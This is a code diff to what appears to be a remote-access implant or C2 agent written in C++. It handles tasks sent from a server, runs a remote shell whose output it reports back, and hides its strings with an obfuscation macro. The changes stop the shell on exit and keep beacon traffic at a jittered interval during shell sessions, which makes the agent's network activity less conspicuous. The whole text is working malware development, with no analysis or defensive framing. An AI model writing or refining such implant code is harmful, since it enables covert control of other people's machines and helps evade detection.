@@ -236,6 +236,7 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
     }
     if (task.contains(MyString(AY_OBFUSCATE("exit")))) {
         if (task.value(AY_OBFUSCATE("exit"), false)) {
+            ShellStop();
             ReportResult(cfg, MyString(AY_OBFUSCATE("exit: stopping")));
             SetRunning(FALSE);
             return true;
@@ -286,6 +287,7 @@ bool sendBeacon(AgentConfig &cfg, bool &unknown) {
             if (tasks.is_array()) {
                                 for (usize i = 0; i < tasks.elements.size(); ++i) {
                     TaskHandler(cfg, tasks.elements[i]);
+                    if (!IsRunning()) break;
                 }
             }
         }
@@ -395,11 +397,19 @@ void BeaconLoop(AgentConfig &cfg) {
         if (jittered < 1000) jittered = 1000;
 
         if (ShellIsRunning()) {
-            MyString out;
-            if (ShellRead(out)) {
-                ReportResult(cfg, out);
+            /* Keep the normal beacon interval while the shell is alive.
+             * The old code did `continue` after a 150 ms sleep, which sent a
+             * /beacon request ~6 times per second for the whole shell session. */
+            int waited = 0;
+            while (waited < jittered && IsRunning()) {
+                MyString out;
+                if (ShellRead(out)) {
+                    ReportResult(cfg, out);
+                }
+                interruptibleSleep(150);
+                waited += 150;
+                if (!ShellIsRunning()) break;
             }
-            interruptibleSleep(150);
             continue;
         }
 
